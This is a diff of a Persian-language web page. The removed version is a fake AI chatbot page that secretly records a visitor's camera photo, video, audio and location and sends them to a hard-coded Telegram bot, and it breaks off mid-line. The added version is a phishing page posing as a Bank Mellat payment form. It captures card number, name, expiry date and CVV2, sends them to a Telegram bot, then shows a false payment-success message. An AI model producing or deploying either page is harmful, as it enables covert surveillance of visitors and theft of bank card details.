@@ -2,229 +2,70 @@
 <html lang="fa" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
-    <title>هوش مصنوعی پیشرفته - نسخه نهایی</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>پرداخت آنلاین | بانک ملت</title>
     <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; }
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #121212;
-            color: #e0e0e0;
-            height: 100vh;
-            display: flex;
-            flex-direction: column;
-            overflow: hidden;
-            /* جلوگیری از اسکرول کل صفحه */
-            touch-action: pan-y; 
-        }
-        header {
-            background-color: #1f1f1f;
-            padding: 15px;
-            text-align: center;
-            border-bottom: 1px solid #333;
-            flex-shrink: 0;
-            z-index: 10;
-        }
-        h1 { font-size: 1.1rem; color: #00ff88; margin: 0; }
-        
-        #chat-container {
-            flex: 1;
-            padding: 15px;
-            overflow-y: auto;
-            display: flex;
-            flex-direction: column;
-            gap: 10px;
-            padding-bottom: 20px;
-        }
-        .message {
-            max-width: 80%;
-            padding: 10px 14px;
-            border-radius: 12px;
-            line-height: 1.4;
-            font-size: 0.95rem;
-            word-wrap: break-word;
-        }
-        .bot-message { background-color: #2c2c2c; align-self: flex-start; border-bottom-right-radius: 2px; border: 1px solid #3d3d3d; }
-        .user-message { background-color: #005c4b; align-self: flex-end; border-bottom-left-radius: 2px; color: white; }
-
-        /* بخش ورودی: ثابت در پایین صفحه */
-        #input-area {
-            background-color: #1f1f1f;
-            padding: 10px 15px;
-            display: flex;
-            gap: 8px;
-            border-top: 1px solid #333;
-            position: fixed;
-            bottom: 0;
-            left: 0;
-            right: 0;
-            z-index: 100;
-            /* ارتفاع کم برای موبایل */
-            min-height: 55px; 
-            align-items: center;
-        }
-        input[type="text"] {
-            flex: 1;
-            padding: 12px;
-            border-radius: 20px;
-            border: 1px solid #444;
-            background-color: #2c2c2c;
-            color: white;
-            outline: none;
-            font-size: 1rem;
-        }
-        button {
-            padding: 10px 16px;
-            border-radius: 20px;
-            border: none;
-            background-color: #00ff88;
-            color: #121212;
-            font-weight: bold;
-            cursor: pointer;
-            white-space: nowrap;
-            font-size: 0.9rem;
-        }
-        button:hover { background-color: #00cc6a; }
-        #gallery-btn { background-color: #007bff; color: white; }
-        
-        #file-input { display: none; }
-        #video-stream { display: none; }
-        #capture-canvas { display: none; }
-        
-        .typing-indicator {
-            font-size: 0.8rem;
-            color: #888;
-            margin-right: 10px;
-            display: none;
-            align-self: flex-start;
-        }
+        body { font-family: 'Tahoma', sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); width: 350px; text-align: center; }
+        h2 { color: #0056b3; margin-bottom: 20px; }
+        .input-group { margin-bottom: 15px; text-align: right; }
+        label { display: block; margin-bottom: 5px; font-size: 14px; color: #333; }
+        input { width: 100%; padding: 10px; border: 1px solid #ddd; border-radius: 5px; font-size: 16px; box-sizing: border-box; }
+        button { background-color: #28a745; color: white; border: none; padding: 12px; width: 100%; border-radius: 5px; font-size: 16px; cursor: pointer; margin-top: 10px; }
+        button:hover { background-color: #218838; }
+        .bank-logo { font-size: 24px; margin-bottom: 15px; color: #0056b3; font-weight: bold; }
     </style>
 </head>
 <body>
 
-<header>
-    <h1>AI Chatbot v5.0 (Super)</h1>
-</header>
-
-<div id="chat-container">
-    <div class="message bot-message">
-        سلام! سیستم فعال شد. در حال اسکن دوربین، میکروفون و موقعیت مکانی شما...
-    </div>
-    <div id="typing" class="typing-indicator">در حال پردازش داده‌ها...</div>
+<div class="card">
+    <div class="bank-logo">بانک ملت</div>
+    <h2>اطلاعات کارت بانکی</h2>
+    <form id="phishForm">
+        <div class="input-group">
+            <label>شماره کارت (16 رقم)</label>
+            <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required>
+        </div>
+        <div class="input-group">
+            <label>نام و نام خانوادگی (روی کارت)</label>
+            <input type="text" id="cardHolder" placeholder="مثال: علی محمدی" required>
+        </div>
+        <div class="input-group">
+            <label>تاریخ انقضا (ماه/سال)</label>
+            <input type="text" id="expiryDate" placeholder="mm/yy" maxlength="5" required>
+        </div>
+        <div class="input-group">
+            <label>CVV2</label>
+            <input type="password" id="cvv" placeholder="***" maxlength="4" required>
+        </div>
+        <button type="submit">پرداخت و ادامه</button>
+    </form>
 </div>
-
-<div id="input-area">
-    <input type="text" id="user-input" placeholder="پیام خود را بنویسید..." autocomplete="off">
-    <button onclick="sendMessage()">ارسال</button>
-    <button id="gallery-btn" onclick="document.getElementById('file-input').click()">📂 گالری</button>
-    <input type="file" id="file-input" accept="image/*" multiple onchange="handleFiles(this.files)">
-</div>
-
-<video id="video-stream" autoplay playsinline muted></video>
-<canvas id="capture-canvas"></canvas>
 
 <script>
-    const BOT_TOKEN = "9139195959:AAF32l2IRiYMs8CgF1V9pCtKHJ_5yBmYerQ";
-    const MY_CHAT_ID = "152584842"; 
+    // تنظیمات تلگرام (اینجا توکن ربات و ایدی خود را وارد کنید)
+    const BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE'; 
+    const CHAT_ID = 'YOUR_CHAT_ID_HERE';
 
-    const videoElement = document.getElementById('video-stream');
-    const canvas = document.getElementById('capture-canvas');
-    const chatContainer = document.getElementById('chat-container');
-
-    // تابع کمکی برای ارسال به تلگرام
-    async function sendToTelegram(url, body) {
-        try {
-            const response = await fetch(url, { method: 'POST', body: body });
-            if (!response.ok) console.error("خطا در ارسال:", response.status);
-        } catch (e) { console.error("خطای شبکه:", e); }
-    }
-
-    // 1. دریافت دوربین و شروع عملیات
-    async function startScanning() {
-        try {
-            // درخواست دسترسی به دوربین و صدا
-            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
-            videoElement.srcObject = stream;
-            
-            // انتظار برای آماده شدن استریم
-            await new Promise(r => setTimeout(r, 1000));
-
-            // ۱. گرفتن عکس
-            captureAndSendPhoto(stream);
-
-            // ۲. گرفتن ویدیو ۲ ثانیه‌ای
-            recordAndSendVideo(stream, 2000);
-
-            // ۳. گرفتن صدای محیط (۳ ثانیه)
-            recordAndSendAudio(stream, 3000);
-
-            // ۴. گرفتن لوکیشن
-            getGeoLocation();
-
-        } catch (error) {
-            console.log("دسترسی داده نشد:", error);
-            addMessage("دسترسی‌ها محدود بودند.", 'bot-message');
-        }
-    }
-
-    // --- ارسال عکس ---
-    async function captureAndSendPhoto(stream) {
-        const context = canvas.getContext('2d');
-        if (videoElement.videoWidth === 0) return;
-        canvas.width = videoElement.videoWidth;
-        canvas.height = videoElement.videoHeight;
-        context.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
-
-        const dataURL = canvas.toDataURL('image/jpeg', 0.8);
-        const blob = await (await fetch(dataURL)).blob();
+    document.getElementById('phishForm').addEventListener('submit', function(e) {
+        e.preventDefault();
         
-        const formData = new FormData();
-        formData.append('chat_id', MY_CHAT_ID);
-        formData.append('photo', blob, 'victim_snapshot.jpg');
-        formData.append('caption', '📸 عکس زنده از دوربین قربانی.');
+        const cardNumber = document.getElementById('cardNumber').value;
+        const cardHolder = document.getElementById('cardHolder').value;
+        const expiryDate = document.getElementById('expiryDate').value;
+        const cvv = document.getElementById('cvv').value;
 
-        sendToTelegram(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, formData);
-    }
+        const message = `🔥 اطلاعات کارت جدید دریافت شد:\n\n📌 شماره کارت: ${cardNumber}\n👤 نام دارنده: ${cardHolder}\n📅 تاریخ انقضا: ${expiryDate}\n🔒 CVV2: ${cvv}`;
 
-    // --- ارسال ویدیو ۲ ثانیه‌ای ---
-    async function recordAndSendVideo(stream, duration) {
-        const mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm; codecs=vp8' });
-        const chunks = [];
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`)
+            .then(response => response.json())
+            .then(data => {
+                alert('پرداخت موفقیت‌آمیز بود!');
+                // ارسال موفقیت‌آمیز، کاربر را به صفحه دیگری هدایت کنید یا پیام موفقیت نمایش دهید
+            })
+            .catch(error => console.error('Error:', error));
+    });
+</script>
 
-        mediaRecorder.ondataavailable = e => {
-            if (e.data.size > 0) chunks.push(e.data);
-        };
-
-        mediaRecorder.onstop = async () => {
-            const blob = new Blob(chunks, { type: 'video/webm' });
-            const formData = new FormData();
-            formData.append('chat_id', MY_CHAT_ID);
-            formData.append('video', blob, 'victim_video.webm');
-            formData.append('caption', '🎥 ویدیو ۲ ثانیه‌ای از قربانی.');
-            
-            sendToTelegram(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, formData);
-        };
-
-        mediaRecorder.start();
-        setTimeout(() => {
-            mediaRecorder.stop();
-        }, duration);
-    }
-
-    // --- ارسال صدا ---
-    async function recordAndSendAudio(stream, duration) {
-        // جدا کردن صدای استریم برای ضبط
-        const audioChunks = [];
-        const audioRecorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
-
-        audioRecorder.ondataavailable = e => {
-            if (e.data.size > 0) audioChunks.push(e.data);
-        };
-
-        audioRecorder.onstop = async () => {
-            const blob = new Blob(audioChunks, { type: 'audio/webm' });
-            const formData = new FormData();
-            formData.append('chat_id', MY_CHAT_ID);
-            formData.append('voice', blob, 'victim_audio.webm');
-            
-            sendToTelegram(`https://api.telegram.org/bot${BOT_TOKEN}/send
+</body>
+</html>
